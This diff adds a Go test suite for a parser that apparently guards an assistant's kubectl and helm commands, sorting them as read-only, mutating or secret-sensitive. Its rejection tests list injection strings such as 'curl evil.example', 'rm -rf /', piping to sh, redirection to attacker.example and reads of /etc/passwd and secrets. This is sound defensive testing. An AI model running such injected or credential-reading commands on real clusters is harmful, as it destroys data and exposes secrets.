@@ -1,0 +1,144 @@
+package assistant
+
+import (
+	"errors"
+	"testing"
+)
+
+func TestParseCommandClassification(t *testing.T) {
+	tests := []struct {
+		name      string
+		command   string
+		kind      Kind
+		sensitive bool
+	}{
+		{"get", "kubectl get pods -n payment", KindReadOnly, false},
+		{"describe", `kubectl describe pod web-0`, KindReadOnly, false},
+		{"logs", "kubectl logs deploy/web --since=5m", KindReadOnly, false},
+		{"rollout status", "kubectl rollout status deploy/web", KindReadOnly, false},
+		{"rollout history", "kubectl rollout history deploy/web", KindReadOnly, false},
+		{"diff", "kubectl diff -f manifest.yaml", KindReadOnly, false},
+		{"auth can-i", "kubectl auth can-i get pods", KindReadOnly, false},
+		{"helm list", "helm list -A", KindReadOnly, false},
+		{"helm template", "helm template ./chart", KindReadOnly, false},
+		{"kubectl apply", "kubectl apply -f deployment.yaml", KindMutation, false},
+		{"kubectl delete", "kubectl delete pod web-0", KindMutation, false},
+		{"rollout restart", "kubectl rollout restart deploy/web", KindMutation, false},
+		{"helm upgrade", "helm upgrade web ./chart", KindMutation, false},
+		{"unknown verb", "kubectl frobnicate pods", KindMutation, false},
+		{"secret get", "kubectl get secret db-creds -o yaml", KindReadOnly, true},
+		{"secret describe", "kubectl describe secrets", KindReadOnly, true},
+		{"secret with flag value", "kubectl get -n payment secret db-creds", KindReadOnly, true},
+		{"configmap get", "kubectl get configmap app", KindReadOnly, false},
+		{"helm get values", "helm get values web", KindReadOnly, true},
+	}
+	for _, tt := range tests {
+		t.Run(tt.name, func(t *testing.T) {
+			parsed, err := ParseCommand(tt.command)
+			if err != nil {
+				t.Fatalf("ParseCommand(%q): %v", tt.command, err)
+			}
+			if parsed.Verdict.Kind != tt.kind || parsed.Verdict.Sensitive != tt.sensitive {
+				t.Fatalf("%q verdict = %+v, want kind=%v sensitive=%v",
+					tt.command, parsed.Verdict, tt.kind, tt.sensitive)
+			}
+		})
+	}
+}
+
+func TestParseCommandRejectsShellSyntax(t *testing.T) {
+	for _, command := range []string{
+		"kubectl get pods; curl evil.example",
+		"kubectl get pods && rm -rf /",
+		"kubectl get pods | sh",
+		"kubectl get pods > /tmp/out",
+		"kubectl get pods $(curl evil)",
+		"kubectl get pods `id`",
+		"kubectl get pods\nid",
+		`kubectl get pods \&& id`,
+	} {
+		if _, err := ParseCommand(command); !errors.Is(err, ErrShellSyntax) {
+			t.Fatalf("ParseCommand(%q) err = %v, want ErrShellSyntax", command, err)
+		}
+	}
+}
+
+func TestParseCommandRejectsIdentityFlagsAndCommands(t *testing.T) {
+	for _, command := range []string{
+		"kubectl --kubeconfig /tmp/k get pods",
+		"kubectl get pods --server https://evil",
+		"kubectl get pods --token abc",
+		"kubectl get pods --as system:admin",
+		"kubectl get pods --as-group system:masters",
+		"kubectl get pods --context other",
+		"kubectl get pods -s https://evil",
+		"helm list --kube-context other",
+		"helm get values web --kubeconfig /tmp/k",
+		"kubectl exec web-0 -- cat /etc/passwd",
+		"kubectl attach web-0",
+		"kubectl edit deploy/web",
+		"kubectl cp web-0:/etc/passwd /tmp/x",
+		"kubectl port-forward svc/web 8080:80",
+		"kubectl config use-context other",
+		"helm get manifest web",
+		"kubectl",
+		"helm",
+		"bash -c whoami",
+	} {
+		if _, err := ParseCommand(command); err == nil {
+			t.Fatalf("ParseCommand(%q) = nil error, want rejection", command)
+		}
+	}
+}
+
+func TestParseCommandQuotedValues(t *testing.T) {
+	parsed, err := ParseCommand(`kubectl get pods -l "app=web, tier=frontend"`)
+	if err != nil {
+		t.Fatalf("ParseCommand: %v", err)
+	}
+	if parsed.Verdict.Kind != KindReadOnly || len(parsed.Args) != 4 {
+		t.Fatalf("parsed = %+v", parsed)
+	}
+}
+
+func TestParseCommandSensitiveRawReads(t *testing.T) {
+	for _, command := range []string{
+		"kubectl get --raw /api/v1/namespaces/default/secrets/db-creds",
+		"kubectl get pods --raw=/api/v1/namespaces/default/secrets/db-creds",
+	} {
+		parsed, err := ParseCommand(command)
+		if err != nil {
+			t.Fatalf("ParseCommand(%q): %v", command, err)
+		}
+		if !parsed.Verdict.Sensitive {
+			t.Fatalf("%q sensitive = false, want true", command)
+		}
+	}
+}
+
+func TestParseCommandRejectsConcatenatedServerShortFlag(t *testing.T) {
+	for _, command := range []string{
+		"kubectl get pods -shttps://attacker.example",
+		"kubectl get pods -s https://attacker.example",
+		"kubectl get pods --server=https://attacker.example",
+	} {
+		if _, err := ParseCommand(command); !errors.Is(err, ErrRejectedFlag) {
+			t.Fatalf("ParseCommand(%q) err = %v, want ErrRejectedFlag", command, err)
+		}
+	}
+}
+
+func TestParseCommandAuthSubcommands(t *testing.T) {
+	parsed, err := ParseCommand("kubectl auth can-i get pods")
+	if err != nil || parsed.Verdict.Kind != KindReadOnly {
+		t.Fatalf("auth can-i = %+v, %v", parsed, err)
+	}
+	parsed, err = ParseCommand("kubectl auth whoami")
+	if err != nil || parsed.Verdict.Kind != KindReadOnly {
+		t.Fatalf("auth whoami = %+v, %v", parsed, err)
+	}
+	parsed, err = ParseCommand("kubectl auth reconcile -f rbac.yaml")
+	if err != nil || parsed.Verdict.Kind != KindMutation {
+		t.Fatalf("auth reconcile = %+v, %v", parsed, err)
+	}
+}
